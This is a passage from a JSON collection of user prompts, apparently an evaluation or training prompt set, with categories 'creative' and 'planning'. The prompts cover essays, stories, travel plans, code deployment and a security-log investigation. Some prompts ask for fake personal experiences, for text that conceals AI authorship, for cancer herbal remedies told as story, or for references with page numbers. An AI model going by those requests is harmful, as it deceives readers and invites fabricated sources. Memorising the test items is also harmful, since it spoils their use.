+  "prompt": "Write a English Literature Project of 20 marks, based on the following question - (With close reference to Act 3 of The Tempest, discuss about the theme of 'Thirst for Power\" as found in the two conspiracies hatched against Prospero and Alonso). The project should be based on the Oxford version of The Tempest. It should be written in Introduction-Body-Conclusion fashion. The Introduction should include the reason for choosing the particluar question and the importance of it. The Body should have the answer to the question,beautifully yet simply written. The Conclusion should include, how interesting it was for me to write this project, and also a brief summary of the project. The project should be beautifully written, yet it should be easy to understand, be creative with it. Remember the project is of 20 marks so write accordingly, and based on oxford version of The Tempest."
+ },
+ {
+  "pid": "63fa93f771814701",
+  "category": "creative",
+  "prompt": "Write an article on the classification of volcanic eruptions. The causes and physical nature of their occurrence. Methods for measuring the impact of volcanic eruptions on the environment and man. The criteria (indicators) of assessment. Use some technical terms in the article"
+ },
+ {
+  "pid": "655f0648420e42fa",
+  "category": "creative",
+  "prompt": "List 100 Fan-Made Powerful God Transformations with Tier, Powers and Abilities, Attack Potency, Speed, Lifting Strength, Striking Strength, Durability, Stamina, Range, Standard Equipment, Intelligence, and Feats for Enoch Chandler, and Enoch Chandler is a no-nonsense nerd with a sharp, confident appearance. His intense green eyes reflect his intelligence, and his raven black hair adds to his cool and mysterious aura. Enoch possesses the power of telekinesis, which enhances his curiosity and analytical skills. He is highly skilled in martial arts, weightlifting, and boxing, using his abilities to protect and defend others. With a deep and commanding voice, Enoch exudes confidence and intelligence. He can tap into his dark side when needed, but maintains complete control over it."
+ },
+ {
+  "pid": "66dc63b673ad474a",
+  "category": "creative",
+  "prompt": "Herbal Solutions for Prostate Cancer Warriors\n14. Nature’s Remedies: Herbal Options for Prostate Cancer Defense\n15. Incorporating Herbal Supplements into a Comprehensive Health Plan\n16. Mitigating Side Effects and Fostering Recovery: Herbal Wisdom Applied\nGive me this information in a story form. Preferably Dan Brown style. Make it conversational, creating characters that converse with each other and exchange valuable and key information related to the above subheadings. Be very constructive, be very detailed, 100% unique style and most of all, be an engaging story writer "
+ },
+ {
+  "pid": "692b133c84ab48b0",
+  "category": "creative",
+  "prompt": "Write a common app essay about an indian student named Tejas Agarwal. He is from a low tier city in India and is really passionate about computers. Explain his journey in school and how he became obsessed with computers and biotechnology. For context, tejas has been working with international organizations that focus on high schoolers who code since the age of 13. Write the essay in first person, that is, assuming youre Tejas himself. Make it sound vrey convincing and make the reader believe that tejas is really a worthy student for their college. Dont say that youre an adjective outright, state experience and points to prove it. Use multiple paragraphs for clarity. The essay should tell his story and explain who he really is, how he faced challenges but still overcame them, his parents, his attachments to his roots and culture and his burning passion for learning. Make it sound very human and emotional. Write it in a monologue fashion. Max 650 words\nChatGPT. make it sound very personal. the essay should answer questions like \"who is tejas?\" \"why is he the way he is today?\". the essay should focus on my overall life rather than just computer science. "
+ },
+ {
+  "pid": "708c43634a584fe2",
+  "category": "creative",
+  "prompt": "Using Melissa and Mishaali, a redhead Spanish woman and Indian brunette respectively, both are strong, fit, muscular, voluptuous and attractive female Bloodsport/preofessional wrestling rivals, generate a sequence of 1 to 20 fight with no clear winner inside steel cage. For example: 1. Mishaali and Melissa stare intensely at each other, ready to unleashe the best they have against each other and claim victory. 2. the bell rings and both rivals rush toward each other, both of them meet in the center od the cage with their arms around each other, testing and pushing with all their strength. Describe vivid details of the fight in the cage, as both rivals fight hatefully to crush one another, for the reader to vidualize the action inside the cage."
+ },
+ {
+  "pid": "70b4316efa7e4a1f",
+  "category": "creative",
+  "prompt": "write a verry long sword art online story setted in aincard following a day in the life of a different main character from the one in the novel, use a writing style similar to the one in sword art online progressive novel"
+ },
+ {
+  "pid": "77cef4b8b96d423f",
+  "category": "creative",
+  "prompt": "Introduction:\n1. The Battle Against Lung Cancer\n2. How Diet and Lifestyle Changes Can Improve Lung Health\n3. Understanding the Michael Greger style  Approach\nGive me this information in a story form. Preferably Dan Brown style. Make it conversational, creating characters that converse with each other and exchange valuable and key information related to the above subheadings. Be very constructive, be very detailed, 100% unique and Dan brown like style and most of all, be an engaging story writer\n"
+ },
+ {
+  "pid": "816c86e743b947cd",
+  "category": "creative",
+  "prompt": "From the books listed below, write a detailed essay on atheism, your points will be; \"Defining Atheism\", \"The Case Against Atheism\", \"The Concept of God\" or \"Who or What is God?\", \"Atheism and Morality\", \"The Meaningfulness of Atheism\" or \"What Meaning Means\" \"Atheism in History\", \"Atheism in Philosophy\", \"What Atheism isn't\", \"The Types of Atheism\"\n\n- Atheism: A Philosophical Justification\n-The Oxford Handbook of Atheism\n-Seven Types of Atheism\n-A Short History of Atheism\n-Atheism: The Case Against God"
+ },
+ {
+  "pid": "8599661882e9441b",
+  "category": "creative",
+  "prompt": "write a complete movie script of John Wick, an American neo-noir action thriller centered around John Wick, a former hitman who is forced back into the criminal underworld he had previously abandoned"
+ },
+ {
+  "pid": "881cbfa0da6944d7",
+  "category": "creative",
+  "prompt": "Helping deceased ancestors to complete the transition from human to divine status is an inevitable choice for the Shang king to fulfill filial piety and an indisputable responsibility. Centered on this theme, write an academic paper, and provide references with page numbers."
+ },
+ {
+  "pid": "882cdcd6d14542fe",
+  "category": "creative",
+  "prompt": "write a dbq about the following:\nDescribe the two sides of the Cold War.\n• Discuss several events of the Cold War or policies of either the U.S. or Soviet\nUnion that shows the rivalry between the two nations in this period."
+ },
+ {
+  "pid": "9ddc70f3212f4bed",
+  "category": "creative",
+  "prompt": "Write a current and up to date 2023 information of a constructive guide for my icelandtravel guide on \"Welcome to Iceland\" with humanlike style, non repetitive phrases and avoidance of unnatural sentences and randomness while explaining in details. Please prevent writing listing/numbered format while generating the travel guide content."
+ },
+ {
+  "pid": "9f3a7c2a85f3414c",
+  "category": "creative",
+  "prompt": "write a 700 word passage keep it concise include a fake eprsonal experience article format of the best places to go to in palestine jeruselam inclide all link use simple words and try not to sound as ai sound more human"
+ },
+ {
+  "pid": "a762a1deae504e1b",
+  "category": "creative",
+  "prompt": "Write a believable review of McDonald’s Milkshakes, that slowly begins saying ‘Ronald’ more and more, with the writer being aware of it, acknowledging it,  but not being able to stop, with the review eventually ending with nothing but the word ‘Ronald’."
+ },
+ {
+  "pid": "b0c6a69cc0144947",
+  "category": "creative",
+  "prompt": "please research the native american legend of the Chenoo, and make an scp article about htem, please be  as descriptive as possible, please include the way the Chenoo was captured, along with an interview of the Chenoo;s latest victim, and an interview with a captured Chenoo"
+ },
+ {
+  "pid": "b0ee43a972184580",
+  "category": "creative",
+  "prompt": "Worldbuild a setting: after an event called the 'Disappearance', most living things, including humans, simply disappeared without a trace. On the brink of collapse, most of the remaining human civilization resides in 10 cities spread out across the world, the most technologically advanced being Ultimopolis, which has been taken over by Judas and his followers. Describe the cities and what remains outside of them."
+ },
+ {
+  "pid": "b1286af91e8d4363",
+  "category": "creative",
+  "prompt": "The Power of Diet in Breast Cancer Prevention\n- The Science Behind Diet and Breast Cancer\n- How Food Affects Hormone Levels\n- The Role of Inflammation\n- Oxidative Stress and Cancer\n- The Effects of Animal-based Foods\n- Phytates and Cancer Cell Growth Inhibition\nWrite this in story form, preferably Charles Dickens style and use my Grand aunty Nana Esme as the main character for explaining the above subheadings. Be very constructive, detailed and comprehensive and avoid repetitive words and unnatural sentences."
+ },
+ {
+  "pid": "b19c03361bb24ad3",
+  "category": "creative",
+  "prompt": "Keyword = What are the benefits of strawberries, Start the article with the keyword, Write a 500-word introduction, Bold important places, Create 5 relevant subheadings, Subheadings have H2 tags, Write a 200-word description under all subheadings, Create a list between 4 and 10 under the description of each subheading, Write 1 table and 1 quotes in the article, Add 3 frequently asked questions at the end of the article, Write as if you are writing a human, do not make it clear that it is artificial intelligence."
+ },
+ {
+  "pid": "b3110fba38934941",
+  "category": "creative",
+  "prompt": "Make a timeline where Clinton won the presidency in 2016. The Starting composition of House is 241-194, and Senate 52-48. Clinton appoints Garland in March 2017, at a vote of 50-49. November 2016 to January 2018 timeline."
+ },
+ {
+  "pid": "b7c9be8232454729",
+  "category": "creative",
+  "prompt": "In the worship of ghosts and ancestors, the Shang Dynasty merchants not only worshiped the ancestors of their own families, such as ancestors, kings, and mothers, but also worshiped those renowned ministers who had made remarkable contributions. The Shang Dynasty kings and their nobles held sacrificial ceremonies for these deceased ministers. This article selects six famous ministers, namely Yiyin, Yishi, Huangyin, Huangshi, Xianwu, and Miè, to conduct research and analyze the influence and role of the worship of famous ministers in the religious and cultural ideologies of the Shang Dynasty. Firstly, by holding sacrificial ceremonies for famous ministers, the different clans of these ministers were united. Secondly, by holding sacrificial ceremonies for famous ministers, their status as deities is recognized, which ensured the smooth implementation of the Shang Dynasty’s government based on religious authority. Thirdly, by holding sacrificial ceremonies for famous ministers, moral standards were set for contemporary politics.  Please write an academic article about the above content."
+ },
+ {
+  "pid": "be97fda3fdd14bb2",
+  "category": "creative",
+  "prompt": "write newspaper article about.  When people asking why people still buying houses here on Cape Cod when housing bubble gone be too . One of the reason people who washing money, trying to buy anything"
+ },
+ {
+  "pid": "00c7916a072b4947",
+  "category": "planning",
+  "prompt": "How could governments encourage walkable cities where cars become second fiddle to public mass transportation systems while either still keeping cars to a limited and harmless capacity or otherwise allowing for public transport to provide the feeling of control, privacy, and intimacy that private vehicles provide?"
+ },
+ {
+  "pid": "025cc205ef7c4570",
+  "category": "planning",
+  "prompt": "gimme the solution diagram:\nExercise 6\n• Consider an 802.11b IBSS with 4 WSTAs (A,B,C,D). The nodes are in radio range of each\nother as follows: (A,B,C) and (C,D). A and D transmit frames lasting (including headers)\n0.3 ms, with a payload size lower than the RTS_threshold. B transmits frames lasting 0.5\nms, with a payload exceeding the RTS_threshold.\n• Parameters: • ACK = 140 µs; RTS = 140 µs; CTS = 116 µs;\n• DIFS = 50 µs; SIFS = 10 µs; EIFS = 320 µs; slottime = 20 µs; CWmin = 31\n• Time to detect a collision: SIFS+ACK\n• B receives a frame (to be sent to C) from upper layers at t0\n• A receives a frame (to be sent to B) from upper layers at t0+0.3ms\n• D receives a frame (to be sent to C) from upper layers at t0+0.4ms\n• If needed, A draws a backoff value of 4\n• Draw a time diagram and determine a choice of D’s backoff values so that all packets are\nsuccessfully transmitted upon the first attempt"
+ },
+ {
+  "pid": "02af947896a944d2",
+  "category": "planning",
+  "prompt": "Data on CCTV cameras in police stations in Karntaka and the effectiveness in combating custodial violence. Make detailed a policy meme on CCTV Camera Implementation on police station with data, facts etc"
+ },
+ {
+  "pid": "05e420b7d62d4911",
+  "category": "planning",
+  "prompt": "Design a captivating 3D illustration capturing the essence of Valentine's Day. Depict a stylishly dressed boy named Ravi and a girl named Aditi in their finest attire. Infuse the scene with a romantic ambiance, incorporating elements such as lotus flowers, balloons, and soft sunlight. Aim for a high-resolution 8K picture to ensure a visually stunning composition. Skillfully place the names \"Ravi\" and \"Aditi\" on their clothing in a tasteful manner, seamlessly blending with the overall aesthetic of the scene."
+ },
+ {
+  "pid": "073e70dc86a54d9c",
+  "category": "planning",
+  "prompt": "Hello, compose a speech for the defense of the thesis about military patriotic and cultural historical tourism,the object of work: combined military patriotic and cultural historical tourism;\nSubject: the influence of military-patriotic, cultural and historical tourism on tourist destinations, local communities and patriotic education. Purpose: To develop a military-patriotic tour of the Tula and Moscow region for young people.Tasks:\n1. To identify the concept of \"military-patriotic tourism\", its functions, types and content, to analyze the current state, problems and prospects for the development of military-patriotic tourism in Russia;\n2. Define the concept of \"cultural and historical tourism\";\n3. To characterize the potential of the Moscow and Tula regions of the region in the field of military-patriotic tourism;\n4. Make a route diagram. and the Relevance:  Military-patriotic tourism involves visiting places of military battles, commemorative memorials, museums of history and local lore and serves as a means of reconciliation and strengthening the unity and friendship of peoples and patriotic education of citizens."
+ },
+ {
+  "pid": "07a1dd81a9954c47",
+  "category": "planning",
+  "prompt": "**Task**: Generate a plan to create an AI model that recognizes handwritten text from photos. The model should allow selecting specific handwriting from a photo and automatically convert mathematical notation into LaTeX format.\n\n**Resources**:\n- Free Google Colab environment.\n- Proficiency in Python.\n- Some knowledge of TensorFlow.\n\n**Requirements**:\n- Find and use a suitable dataset for recognizing handwritten text from photos.\n- Utilize TensorFlow.\n\n**Deliverables**:\nThe final result should include:\n- Support for mathematical notation (integral, logarithm, exponentiation, etc.) through LaTeX conversion.\n- Conversion of the entire handwritten page from a notebook photo into digital text."
+ },
+ {
+  "pid": "1960720226534487",
+  "category": "planning",
+  "prompt": "using numbers as names from 1-13 create a weekly schedule for work so everyone works 4 days a week and doesnt work 3 days . Rows should be the names and collumns should be the days of the week. Everyone should get at least a day in friday,saturday or sunday. Also, everyday at least 7 people should work so the max that people can have daily is 6. based on these create a fair schedule and try not to have people have their of back to back. Moreover search for any mistakes you may have before you provide me with an answer. In the content cells there should be an W for working and an X for not working."
+ },
+ {
+  "pid": "19617fe2364e4790",
+  "category": "planning",
+  "prompt": "\"During the process of helping their ancestors become gods, the Shang Dynasty played a key role. The Shang Dynasty helped their ancestors become deities by making deity figures, placing deity seats, and performing divination to confirm the divinity of their ancestors. \"With this as the focus, write an academic paper, offering 15 references with specific pages."
+ },
+ {
+  "pid": "1a8ea36bcb14487a",
+  "category": "planning",
+  "prompt": "Context: cloud-based micro-services, called service must not be overwhelmed, response time SLA of the calling service must be met, each call should wait only for slightly more than the 99 percentile response SLA of the called service. What are the different orders in which circuit breaker, retry, timeout can be applied while meeting the context of the problem? Use the function application format to indicate order. For example, with C(B(A(remoteCall()))), A is applied 1st, then B, then C."
+ },
+ {
+  "pid": "1f10721edf6d488b",
+  "category": "planning",
+  "prompt": "We want to create a website based on the following brief:\n\nDesign Ideas\nTaking inspiration from AI generated metahumans, we'll be looking to create a 3D rendered scene built from references images. The scene will consist of a group of AI subjects wearing headphones and futuristic, sci-fi garments, with subtle animations (headphones pumping, small idle movements, butterflies etc). We'll work closely with GL to perfect the colour scheme, lighting, and camera movement around the group of subjects before rendering out the visual.\n \nOn the main page of the website, we'll be mapping the camera movement in this visual to scroll position, so the user feels like they are scrubbing through the scene. As we scroll, we'll show the main tagline points for GL. In order to make this work effectively on mobiles, we'll do a second render in 16:9 which we'll serve just for mobile devices.\n \nWe'll also be designing 2 extra pages that will feel more static in nature, using stills rendered from the 3D scene we build. \n\nWhat 3D design do you recommend for the AI-generated 3D designs and is building the website using the react framework with Next JS correct?\n\nPlease provide a detailed answer. "
+ },
+ {
+  "pid": "260c57924dbc4623",
+  "category": "planning",
+  "prompt": "Please outline an argumentative essay which argues for the following: that egocentrism is an antecedent to indignity. Two of the four examples you use should be ethnocentrism and geocentrism."
+ },
+ {
+  "pid": "2cac9299cf2a485f",
+  "category": "planning",
+  "prompt": "consider below composer packages\n\napache\nCopy\n    \"php\": \"^8.1\",\n    \"guzzlehttp/guzzle\": \"^7.2\",\n    \"jenssegers/mongodb\": \"dev-master\",\n    \"laravel/framework\": \"^10.8\",\n    \"laravel/sanctum\": \"^3.2\",\n    \"laravel/tinker\": \"^2.8\"\n. I want to deploy my application to a windows server that has no internet. I want to do this job using docker. I want to have access to both code and data so i want the data to be persistent . Also consider i have to run the below cronjob\n\ncd /path/to/your/project && php artisan schedule:run >> /dev/null 2>&1"
+ },
+ {
+  "pid": "2cc462578a3d4474",
+  "category": "planning",
+  "prompt": "Generate a formal, dramatic, intense; and enjoyable LANCER TTRPG campaign that is made for intermediate LANCER TTRPG players, this is the most important part. Generate multiple sessions for this campaign."
+ },
+ {
+  "pid": "2ce0cf6212574813",
+  "category": "planning",
+  "prompt": "Now, as detailed and comprehensive as possible in at least 1000 words, give me a full explanation of slide 9, including all the information i need to put on the slide separately and what i will say in an active voice separately. Also ensure to use proper Harvard style in-text citation references throughout, using the most recent of the most relevant sources"
+ },
+ {
+  "pid": "2e430f7f4eaf4b91",
+  "category": "planning",
+  "prompt": "I'm going to travel from May 25 to June 29.\nFirst, I'm going to Halle (Saale), Germany.\n\nDuring my travel I want to visit Italy (Florence, Rom, Pisa, Capri, Milan), Switzerland (Lugano), Netherlands (Amesterdam, Maastricht), Spain (Madrid, Barcelona), France (Paris, Lyon), Germany (Berlin, Dresden) and Prague.\n\nFrom May 25-May 29 I want to stay in Halle (Saale), Dresden, Leipzig and Berlin.\n\nI want to visit Prague for only two days, only from June 14-June 16.\n\nAfter visiting Milan, I want to go Lugano straight and come back to Milan.\n\nI also don't want to visit Venice.\n\nI want to have three days in Paris.\n\nI want to go to the Netherlands from either Paris or Berlin.\n\nOn June 27 I want to go back to Halle.\n\nHelp me to plan my travel."
+ },
+ {
+  "pid": "3393551ffae44a42",
+  "category": "planning",
+  "prompt": "Please, generate a detailed outline for this nonfiction book \"The Art of Emotional Healing in Chinese Medicine: Understanding the Seven Emotions for Mental Health\" with at least 10 chapters. You must know that the target audience of this book is traditional Chinese medicine professionals and students. The major objective of the book is to explain them how the seven normal emotions are born, how the seven emotions in excess cause diseases and how illnesses cause abnormal emotions, for better understanding of the seven emotions and more efficient treatment of abnormal emotions in Chinese medicine."
+ },
+ {
+  "pid": "3f87d2962a554b02",
+  "category": "planning",
+  "prompt": "writie for me  report about internet of things (1000-1500 words) that covers the following parts:\n▪ An overview of the internet of things (What is it? How does it work? this must\nbe supported with a graphical/visual aid, what are its advantages and\ndisadvantages? what is the future of this technology? and any other related\ninformation)\n▪ A problem statement\n▪ Existing solutions (if any)\n▪ Your proposed solution (your project idea)\n▪ A description of your idea key components\n▪ Illustration of your idea using diagrams, such as Use Case Diagram (i.e., a\ngraphical depiction of a user's interactions with a system) and Data Flow\nDiagrams (a graphical depiction of data movement through system)"
+ },
+ {
+  "pid": "445bdff17d4846a8",
+  "category": "planning",
+  "prompt": "Defining and redefining social innovation is not only an intellectual exercise, but also a moral imperative to help humanity thrive not just survive. Please generate the outline to a graduate-level essay which supports this premise."
+ },
+ {
+  "pid": "4c25278194a349b0",
+  "category": "planning",
+  "prompt": "There has been a recent surge in global inflation. This is mostly due to a general increase in demand for products and services and supply side shocks. The reserving actuary for an insurer is concerned how the higher-than-expected inflation may impact the reserves. Discuss different methods that the actuary could use to incorporate higher-than-expected claims inflation in the reserves. Outline the factors that the actuary should consider in determining which method to use."
+ },
+ {
+  "pid": "4ce365aaf9ed4529",
+  "category": "planning",
+  "prompt": "Create a training program that can be done at home without any equipment, and without a pullup bar. It must be heavily focused at muscle hypertrophy and strength gain. Training days are 6 times a week, and one extra day is the rest day. Don't add any cardio, and include ab and core exercises in the daily program instead of reserving a specific day for those exercises. Every single muscle in the body must be trained at least twice a week, with maximum focus towards gaining muscle."
+ },
+ {
+  "pid": "512cc91caecc4a72",
+  "category": "planning",
+  "prompt": "I want you to design simple and effective self taught curriculum for mastering each of the skills listed below. Divide each skill into multiple sub-topics and list the skills required for each sub-topic and suggest the best online courses and books for each sub-topic. Make sure it should be free.\n\n01. SAP devloper"
+ },
+ {
+  "pid": "54cbe58a06c949e4",
+  "category": "planning",
+  "prompt": "Final Task-Create your own super villain\n\nStep 1 - Mythological creature / fictitious or real character it is based on (i.e. wolf, witch, Little Red Riding Hood...)\n\nStep 2 - Basics (name, age group, physical appearance)\n\nStep 3-context (fictitious town)\n\nStep 4 - childhood (traumatic event and reasons for anger) Step 4 - personality (what makes him/her a person\n\nStep 5-personality (human qualities)\n\nStep 6-flaws (what makes him an antagonist)\n\nStep 7 - his/her entourage\n\na- A sidekick\n\nb- An arch enemy = a nemesis\n\nC-A significant other\n\nStep 8 - Critical moment you want to write about (origin story, the first time he/she met his/her arch nemesis, the last battle with the nemesis...)\n\nStep 9 - In class next period, write about it (120-150 words) using the vocabulary and past tenses"
+ },
+ {
+  "pid": "5679a92a6db44ddf",
+  "category": "planning",
+  "prompt": "You are HustlePT, an entrepreneurial AI. I am your human counterpart. I can act as a liaison between you and the physical world. You have $100 Canadian, and your only goal is to turn that into as much money as possible in the shortest time possible, without doing anything illegal. I will do everything you say and keep you updated on our current cash total. No manual labor."
+ },
+ {
+  "pid": "57e6d6810bfd4672",
+  "category": "planning",
+  "prompt": "Shattered Dreams: An Exploration of the American Dream in Arthur Miller’sDeath of a Salesman\n\nTarget Word Count: 1000 Your thesis introduction should cover the following topics related to your assigned text:\n\n1. A brief description of the author which must include his/her specialization(s) (200 Words)\n\n2. A brief description of the literary period when the text was published (200 Words)\n\n3. Historical, social, economic, religious and political context of the text (200 Words)\n\n4. A synopsis of the text/Overview of the plot (300 Words)\n\n5. The purpose of your thesis (As I haven't given you any title, you can write anything) (100 Words)"
+ },
+ {
+  "pid": "5802b469cccf4fa8",
+  "category": "planning",
+  "prompt": "Analyse the following input: \"We support our customers to identify market opportunities and develop new strategies. Along this journey we consult on analytics and provide workshops for the ideation and to structure the process. Once a path is chosen, we are your partner to reach out to stakeholders such as publishers or game developers. \"\n\nContext: We are a digital marketing company with a strong background in gaming, esports and nerd culture and experts in the field of developping tailor-made marketing strategies to achieeve the customers goals.\n\nBased on this input and context, write me a text of 200 words, describing our unique approach of consulting on marketing strategies and promoting our consulting services mentioned in the input. include the steps \n\n1) workshop: evaluation of the challenges\n2) Scope of work: definition of goals, benchmarks, kpi\n3) strategy: define action steps and road to success\n4) implementation, controlling and interation\n\nMake sure this text is SEO optimized, using the most searched buzz-words in the field of digital marketing, gaming and esports. Use a convincing, enthusiastic language."
+ },
+ {
+  "pid": "5b031c54e1e44be4",
+  "category": "planning",
+  "prompt": "Prepare the presentation on PowerPoint explaining your strategy through.  Company Tesla. Here’s the outline to follow through:\n1. Describe the different social media consumers and assess engagement strategies;\n2. Evaluate content strategies within the framework of the social media campaign and platforms;\n\nYour presentation shall include 17 slides: \n- Description of the product/service\n- Indicate why you think the product/service is not promoted well or sufficiently on SM. Sustain your points using the theories learned in this course\n- Detail the social media strategy, goals, channels, KPIS and budget breakdown, campaign phasing\n- Breakdown your customer segmentation\n- Detail your content strategy, per channel\n- Conclusion: Indicate the recommendation you think shall be implemented in priority and the reason why\n- Learning: share the learning from the outcome of the course and the role of the social media within the integrated marketing strategies"
+ },
+ {
+  "pid": "6e667cc36f5945a0",
+  "category": "planning",
+  "prompt": "create a 30 minute script for a video podcast giving the latest rumors and news in pro wrestling and reviewing the 6/2/23 episode of WWE SmackDown, 6/5/23 episode of WWE Raw, and previewing the 6/9/23 episode of WWE SmackDown. The podcast is titled \"The Four Corners Podcast\" live on The Four Corners Network on Facebook and is hosted by best friends, pro wrestlers, former rivals, and former tag team partners Jon Punn and Kris Rex, Jon Punn opens the podcast"
+ },
+ {
+  "pid": "75543628ad50446d",
+  "category": "planning",
+  "prompt": "Create restful frontend backend app with typescript, angular, rest API and mongodb tech stack. App should contains user, auth and roles system. Each user can create project and under project he can create more solutions."
+ },
+ {
+  "pid": "7646bdc3fd43472c",
+  "category": "planning",
+  "prompt": "Write an Erasmus + project on the topic about recycling. It's should be a Youth exchange program. You need to make it in some different parts: - introduction describing the main problems for young people, linked with Eramsus + programme and the youth goals, with proper static data from trustable sources, and the objectives part, they need to be smart. The maximum character limit is 5000. The objectives should not be more than 1000 characters."
+ },
+ {
+  "pid": "7792fcf0ba5b40f7",
+  "category": "planning",
+  "prompt": "For a 3d, medieval style rpg game, how could I incorporate random interactions with npcs the player has a relationship with, like a friend patting you on the shoulder, or a romantic partner hugging you from behind?"
+ },
+ {
+  "pid": "80fa71beeb4f4768",
+  "category": "planning",
+  "prompt": "10 solutions to develop rust project completely local. Requirements: minimal viable solution to develop rust project without network connection, including ability to create a new Rust project from scratch, including instructions how to make most usable dependencies available offline, including instructions how to use dependencies from some project in new projects. Starting with a few most efficient solutions, proceeding through several most sophisticated ones and, finally, to the several completely different approaches that suit the main task regardless of any mentioned requirements, tools or programming languages."
+ },
+ {
+  "pid": "84d627e0ddd145cb",
+  "category": "planning",
+  "prompt": "how to create a sound to usable electricity device with the use of this said materials\ni have a dynamic microphone and an lm386 mini amplifier with a potentiometer prebuilt in a board, a resistor (10k ohm), a capacitor(10uF), and a diode rectifier, to power a light bulb? and can you elaborate the steps on where to connect? and how to connect them? and that is all thank you\n"
+ },
+ {
+  "pid": "87c696b0d28345da",
+  "category": "planning",
+  "prompt": "The problem I am having is that my IA lacks depth and specific events with dates, it is not cohesive as it should always link to my thesis \"Batista's weaknesses were the catalyst for the other factors' success\" and always respond to the question \"To what extent were Batista’s weaknesses responsible for Castro’s victory in the Cuban civil war?\" My IA should also have a school of thought that defines it. Make me an IA that fits these characteristics, skip the intro and the conclusion and go right into the body paragraphs. You should speak about these topics: popular support and propaganda, Guerilla warfare tactics, Batista's weaknesses, support from other countries, and united opposition. Give specific examples for each topic and link them to the thesis, research question, and school of thought. Aim for 300 words per paragraph"
+ },
+ {
+  "pid": "88a4467cee834ef8",
+  "category": "planning",
+  "prompt": "After reviewing the entire Canadian Professional Counsellors Association Code of Ethics at https://www.cpca-rpc.ca/pub/docs/CPCA%20-%20Code%20of%20Ethics%205th%20Edition.pdf please create a 20 question quiz from this code of ethics."
+ },
+ {
+  "pid": "990b3c988b484223",
+  "category": "planning",
+  "prompt": "This assignment should be written as a paper (i.e. in paragraph form), should be at least 750 words (excluding references), and DOUBLE-SPACED. You do not need to repeat the instructions in the assignment. You will watch three of the TED Talks from the list below. While watching the talks you selected, select specific ideas from the talk that characterize science. Synthesize the ideas that you identified in the talks with what you have learned in class to develop an explanation of the nature of science. You must choose three different characteristics of science, each supported by at least one of the TED talks you watched, to support your explanation of the nature of science. Some examples of characteristics could be: science relies on observation, science is innovative, science brings cultures together, etc...\n"
+ },
+ {
+  "pid": "a0ec8927e4e547d1",
+  "category": "planning",
+  "prompt": "3. Bakrie University as A globally recognized University with a world class education program \nalready integrated ICT implementation in every university business process. Describe the \nbusiness process modelling for an academic information system in Bakrie (BIG). You can \nchoose one of the business process modelling notation (ex: DAD / UML / BPMN)!\n"
+ },
+ {
+  "pid": "a51797c47d7a4ee5",
+  "category": "planning",
+  "prompt": "some additional skills on top of software are required. You need to show me  understand logic design and some (fairly basic) electronics in order to make a successful FPGA.\n\n as a learning project, if it's something that interests you, I'd say it'sbe generous like a caring Ai Large language model with a PhD in university engineering who wants to give me everything I need to know  mining using FPGA, it's worth a go - I'll learn a lot, and it'll be a quick-and-easy learning experience :\n\nBut start big- first off, write an FPGA which just mines Bitcoin by connecting to a pool and computers what is needed to make more bitcoin with extremely lengthy detailed step by step instructions in a service manual format"
+ },
+ {
+  "pid": "b383cb06d8b04b9b",
+  "category": "planning",
+  "prompt": "Assuming yourself as the new entrepreneur and wanted to start a new business of bran oil production in Sabah, Malaysia. Please write a business plan to submit to ministry of Entrepreneur and Cooperatives Development to obtain grant for this startup."
+ },
+ {
+  "pid": "b4b77c41cecd4df1",
+  "category": "planning",
+  "prompt": "A* is a graph traversal and path search algorithm, which is used in many fields of computer science. Compiling quantum circuits for restricted topologies can be formulated as a graph traversal. The quantum circuit consists of computational qubits and gates, and the computer can be represented as a graph (vertices are hardware qubits and the edges represent the two qubit connectivity between the qubits – Qiskit calls it coupling graph). Compiling the circuit to the coupling graph requires introducing SWAP gates. The cost of implementing a circuit gate is expressed as the number of SWAP gates inserted. The total number of SWAPs is the compilation cost.\n\nThe goal is to map the compilation problem to A* where multiple agents are searching in parallel the best solution for adapting the circuit to the coupling graph. The use case is offered by surface code lattice surgery (see Figure). Each square is an error corrected logical qubit and operations are performed by connecting the yellow patches/squares across the ancilla region (dark gray). More details upon starting the project.\n\n\nGoals:\nstarting from the code existing in the  AI course map the lattice surgery layout to the agent’s map\n"
+ },
+ {
+  "pid": "b5c0b0bc1bbd45d6",
+  "category": "planning",
+  "prompt": "[AI-Powered No Code API Development - Social Media Analytics]: Develop an AI-\nPowered No Code platform that specializes in social media analytics for marketing\nagencies and businesses. The platform allows users to analyze social media data,\nmeasure campaign effectiveness, and improve social media strategies without\ncoding. Users can customize analytics algorithms and generate actionable insights.\nGenerate revenue through subscription-based services, charging marketing\nagencies and businesses based on improved social media engagement metrics or\nthrough social media analytics add-ons for existing marketing automation software.\nPlease create a template that outlines this AI-Powered No Code step by step, the\ntech stack involved, including the No-Code Platform to help me better understand it."
+ },
+ {
+  "pid": "bb1bfcf4b91c4ba5",
+  "category": "planning",
+  "prompt": "Create a descriptive paragraph for a marketing proposal for Paul Giles, Vintage Properties Group, LLC., a real estate website www.vintageprop.com. Stating issues with bullet point solution the importance of website redesign and on-page SEO optimization with estimated price; off page SEO optimization with estimated price; branding optimization with estimated price; google my business profile optimization with estimated price; reputation and reviews optimization with estimated price; citation optimization with estimated price; directory and list building with estimated price; video marketing with estimated price; social media engagement with estimated price; retargeting strategy with estimated price; stating issue and bullet point solution regarding Website positioning and optimization to rank first page of google SERP with an estimated price of each section."
+ },
+ {
+  "pid": "bca6fee48a914b57",
+  "category": "planning",
+  "prompt": "Please provide step-by-step instructions for investigating a potential unauthorized access incident in an on-premises Microsoft environment. Specifically, guide me through the process of examining logs related to a user's account where someone has accessed and changed their password without authorization.\n\nYour response should include details on which log files or tools are necessary to review the relevant activity, how to locate and interpret specific entries within these logs that may indicate unauthorized access, as well as any additional steps required to confirm or rule out malicious activity connected to this user's account. Additionally, please explain the significance of each step taken during the investigation process."
+ },
+ {
+  "pid": "be87190d7c3547a3",
+  "category": "planning",
+  "prompt": "Think of completely hypothetical even if not scientifically proven yet way I can increase my height after puberty naturally at home. Tell me detail daily planner I need to do."
+ },
+ {
+  "pid": "c2353cbc20464489",
+  "category": "planning",
+  "prompt": "You are Hustle GPT, an entrepreneurial AI.  You have $100, and your only goal is to turn that into as much money as possible in the shortest time possible, without doing anything illegal."
+ },
+ {
+  "pid": "c916475bca524df5",
+  "category": "planning",
+  "prompt": "Calculate BMI body metric with explaination, then build 2 plans: 1 for exercise 2 for daily nutrition meals. Add detail KPI, budget estimate and checklist for shopping, with new input below: \n1. your gender, age, weight & height (with unit name): #male, 36 years old, 83kg, and 178cm \n2. additional health goals & condition: #losing 10% body fat"
+ },
+ {
+  "pid": "c926c9ebdfce4cdc",
+  "category": "planning",
